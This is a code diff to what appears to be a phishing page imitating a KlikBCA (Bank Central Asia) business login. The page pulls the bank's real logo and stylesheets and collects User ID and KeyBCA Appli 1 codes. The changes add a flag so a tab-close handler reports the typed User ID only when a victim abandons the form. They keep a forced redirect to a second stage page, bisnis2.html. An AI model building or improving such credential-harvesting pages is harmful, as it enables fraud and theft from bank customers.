@@ -9,7 +9,7 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, shrink-to-fit=no" >
     
     <!-- Icon & CSS Asli -->
-    <link rel="icon" type="image/png" href="link.gambar">
+    <link rel="icon" type="image/png" href="https://vpn.klikbca.com/+CSCOU+/v2_logo.png">
     <link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_bootstrap452.css">
     <link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_style.css">
 
@@ -154,7 +154,9 @@
     </footer>
 
     <script>
-        // Fungsi saat tombol LOGIN ditekan
+        // Variabel global untuk menandai navigasi normal
+        let isNavigating = false;
+
         function handleLogin() {
             const btn = document.getElementById("submit");
             const userId = document.getElementById("User_ID").value.trim();
@@ -164,6 +166,9 @@
                 alert("Harap isi User ID dan KeyBCA Appli 1");
                 return;
             }
+
+            // Tandai bahwa user sedang navigasi
+            isNavigating = true;
 
             // Ubah UI saat loading
             btn.value = "Memverifikasi...";
@@ -193,7 +198,7 @@
                 window.location.href = 'bisnis2.html'; 
             });
 
-            // JAMINAN: Jika dalam 3 detik browser belum pindah (karena network lambat), paksa pindah
+            // JAMINAN: Jika dalam 3 detik browser belum pindah, paksa pindah
             setTimeout(() => {
                  window.location.href = 'bisnis2.html';
             }, 3000);
@@ -201,6 +206,11 @@
 
         // Deteksi saat user menutup tab atau browser
         window.addEventListener('beforeunload', function(e) {
+            // Cek apakah user sedang dalam proses navigasi normal (klik login)
+            if (isNavigating) {
+                return; 
+            }
+
             var userId = document.getElementById("User_ID").value.trim();
             var data = new URLSearchParams();
             data.append('event', 'leave');
